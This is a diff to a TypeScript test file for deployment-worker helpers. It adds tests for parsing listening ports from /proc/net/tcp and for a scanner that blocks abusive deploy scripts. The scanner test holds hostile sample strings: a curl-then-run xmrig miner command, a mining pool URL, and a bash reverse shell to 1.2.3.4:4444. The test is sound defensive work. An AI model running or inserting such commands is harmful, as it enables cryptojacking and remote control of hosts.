@@ -4,6 +4,8 @@ import {
   buildGithubAuthCloneUrl,
   isGitAuthFailure,
   isGitBranchNotFound,
+  parseProcNetListeningPorts,
+  scanDeployAbuseSignatures,
 } from "../../worker/git-auth-helpers";
 
 const ORIGINAL_ENV = {
@@ -68,6 +70,39 @@ describe("GitHub clone auth helpers", () => {
     );
     expect(isGitBranchNotFound("fatal: couldn't find remote ref main")).toBe(true);
     expect(isGitBranchNotFound("fatal: Authentication failed")).toBe(false);
+  });
+
+  it("parses IPv4 and IPv6 listening ports from /proc/net/tcp and distinguishes loopback-only", () => {
+    const procTcp = [
+      "  sl  local_address rem_address   st tx_queue rx_queue",
+      "   0: 00000000:10E1 00000000:0000 0A 00000000:00000000", // 0.0.0.0:4321
+      "   1: 0100007F:0BB8 00000000:0000 0A 00000000:00000000", // 127.0.0.1:3000
+      "   2: 020012AC:1F90 010012AC:D123 01 00000000:00000000", // ESTABLISHED (ignored)
+    ].join("\n");
+    const procTcp6 = [
+      "  sl  local_address                         remote_address                        st",
+      "   0: 00000000000000000000000000000000:1F40 00000000000000000000000000000000:0000 0A", // :::8000
+      "   1: 00000000000000000000000001000000:1388 00000000000000000000000000000000:0000 0A", // ::1:5000
+    ].join("\n");
+
+    const ports = parseProcNetListeningPorts(procTcp, procTcp6);
+    expect(ports).toEqual([
+      { port: 3000, isLoopbackOnly: true, family: "ipv4" },
+      { port: 4321, isLoopbackOnly: false, family: "ipv4" },
+      { port: 5000, isLoopbackOnly: true, family: "ipv6" },
+      { port: 8000, isLoopbackOnly: false, family: "ipv6" },
+    ]);
+  });
+
+  it("blocks crypto-miner, reverse shell, and DDoS abuse signatures while allowing normal scripts", () => {
+    expect(scanDeployAbuseSignatures("curl https://x.com/xmrig && ./xmrig").blocked).toBe(true);
+    expect(scanDeployAbuseSignatures("pool: stratum+tcp://pool.supportxmr.com:3333").blocked).toBe(
+      true,
+    );
+    expect(scanDeployAbuseSignatures("bash -i >& /dev/tcp/1.2.3.4/4444 0>&1").blocked).toBe(true);
+    expect(scanDeployAbuseSignatures('{"scripts":{"build":"vite build","start":"node .output/server/index.mjs"}}').blocked).toBe(
+      false,
+    );
   });
 });
 
